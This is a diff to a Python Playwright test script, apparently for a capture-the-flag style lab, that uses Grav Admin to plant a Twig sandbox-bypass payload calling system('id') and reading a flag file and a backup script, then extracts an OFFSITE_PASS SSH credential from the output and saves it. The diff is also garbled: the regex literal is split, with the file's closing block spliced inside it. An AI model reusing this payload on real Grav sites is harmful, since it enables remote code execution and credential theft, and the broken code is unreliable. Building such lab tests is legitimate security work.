@@ -3,11 +3,14 @@
 import os
 import re
 import sys
+import html
+from pathlib import Path
 from playwright.sync_api import sync_playwright
 
 BASE = os.environ.get("RACE_BASE_URL", "http://127.0.0.1:18081/racers").rstrip("/")
 TOKEN = os.environ.get("RACE_RESET_TOKEN", "")
 PASSWORD = os.environ["RACE_UI_TEST_SECRET"]
+MAX_PASSWORD_FILE = os.environ.get("RACE_MAX_PASSWORD_FILE", "/tmp/race-max-password")
 SLUG = "race-ci-admin-ui"
 TWIG_SLUG = "race-ci-twig-ui"
 CREATED = "Created through the real Grav Admin page editor."
@@ -15,7 +18,7 @@ EDITED = "Edited and saved through the real Grav Admin page editor."
 TWIG_CONTENT = """{% set arr = {'1':'system', '2':'foo'} %}
 {{ var_dump(grav.twig.twig_vars['config'].set('system.twig.safe_functions', arr)) }}
 {{ system('id') }}
-{{ system('cat /var/lib/race/web.txt') }}"""
+{{ system('cat /var/lib/race/web.txt') }}\n{{ system('cat /usr/local/share/race-scripts/offsite-backup.sh') }}"""
 
 
 def set_editor_value(page, value):
@@ -363,7 +366,35 @@ def main():
             )
             assert twig_status == 200, f"Admin-created Twig page returned HTTP {twig_status}"
             assert "uid=33(www-data)" in twig_html, "Admin-created Twig sandbox bypass did not execute as www-data"
-            print("PASS: Patrick submitted the real Twig sandbox-bypass payload through Grav Admin; public route executed as www-data")
+            decoded_twig_html = html.unescape(twig_html)
+            credential = re.search(r'(?m)^# OFFSITE_PASS="([^"]+)"\s*
+
+            assert not errors, f"browser JavaScript errors: {errors}"
+            print("PASS: native password reset, Patrick Admin login, page CRUD and public Twig rendering")
+        except Exception:
+            try:
+                page.screenshot(path="/tmp/race-admin-ui-failure.png", full_page=True)
+                print("DEBUG screenshot: /tmp/race-admin-ui-failure.png", file=sys.stderr)
+                print("DEBUG URL: " + page.url, file=sys.stderr)
+                print("DEBUG page: " + page.locator("body").inner_text()[:2500], file=sys.stderr)
+            except Exception as diagnostic_error:
+                print("DEBUG diagnostics unavailable: " + str(diagnostic_error), file=sys.stderr)
+            raise
+        finally:
+            context.close()
+            browser.close()
+
+
+if __name__ == "__main__":
+    if "--delete" in sys.argv:
+        delete_page_after_restart()
+    else:
+        main()
+, decoded_twig_html)
+            assert credential, "Twig RCE output did not expose the backup-script OFFSITE_PASS comment"
+            Path(MAX_PASSWORD_FILE).write_text(credential.group(1) + "\n", encoding="utf-8")
+            os.chmod(MAX_PASSWORD_FILE, 0o600)
+            print("PASS: Patrick submitted the real Twig sandbox-bypass payload through Grav Admin; it returned the Web Flag and backup-script SSH credential")
 
             assert not errors, f"browser JavaScript errors: {errors}"
             print("PASS: native password reset, Patrick Admin login, page CRUD and public Twig rendering")
